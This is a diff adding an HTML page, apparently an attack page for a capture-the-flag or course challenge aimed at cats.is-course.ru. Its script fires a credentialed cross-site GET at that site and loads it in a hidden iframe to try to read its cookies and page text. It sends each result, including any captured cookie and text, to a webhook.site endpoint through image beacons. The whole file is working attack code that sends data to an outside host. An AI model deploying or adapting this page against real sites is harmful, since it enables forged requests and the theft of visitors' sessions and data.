@@ -1,0 +1,72 @@
+<!doctype html>
+<html lang="en">
+<meta charset="utf-8">
+<meta name="viewport" content="width=device-width, initial-scale=1">
+<meta name="referrer" content="no-referrer">
+<title>Challenge GET and session check</title>
+<body>
+<p id="status">Waiting for the challenge browser.</p>
+<script>
+(function () {
+  const status = document.getElementById("status");
+  const hookId = new URLSearchParams(location.hash.slice(1)).get("hook");
+  if (!hookId || !/^[0-9a-f-]{36}$/i.test(hookId)) {
+    status.textContent = "No webhook configured.";
+    return;
+  }
+
+  function report(event, details) {
+    const url = new URL("https://webhook.site/" + hookId);
+    url.searchParams.set("event", event);
+    if (details) {
+      for (const key of Object.keys(details)) {
+        url.searchParams.set(key, String(details[key]));
+      }
+    }
+    const beacon = new Image();
+    beacon.referrerPolicy = "no-referrer";
+    beacon.src = url.toString();
+  }
+
+  status.textContent = "Sending a credentialed GET and checking browser isolation…";
+  report("cats-home-get-started");
+
+  fetch("https://cats.is-course.ru/", {
+    method: "GET",
+    mode: "no-cors",
+    credentials: "include",
+    cache: "no-store",
+    referrerPolicy: "no-referrer"
+  }).then(function (response) {
+    report("cats-home-get-finished", {
+      response_type: response.type,
+      visible_status: response.status
+    });
+  }).catch(function (error) {
+    report("cats-home-get-error", { error: error.name });
+  });
+
+  const frame = document.createElement("iframe");
+  frame.hidden = true;
+  frame.onload = function () {
+    try {
+      const cookie = frame.contentDocument.cookie;
+      const bodyText = frame.contentDocument.body
+        ? frame.contentDocument.body.innerText
+        : "";
+      report("cross-origin-read-succeeded", {
+        cookie: cookie,
+        page_text: bodyText.slice(0, 2000)
+      });
+      status.textContent = "The browser allowed a page read; the result was sent to the webhook.";
+    } catch (error) {
+      report("cross-origin-read-blocked", { error: error.name });
+      status.textContent = "The browser blocked reading the cats page from this site.";
+    }
+  };
+  frame.src = "https://cats.is-course.ru/";
+  document.body.appendChild(frame);
+})();
+</script>
+</body>
+</html>
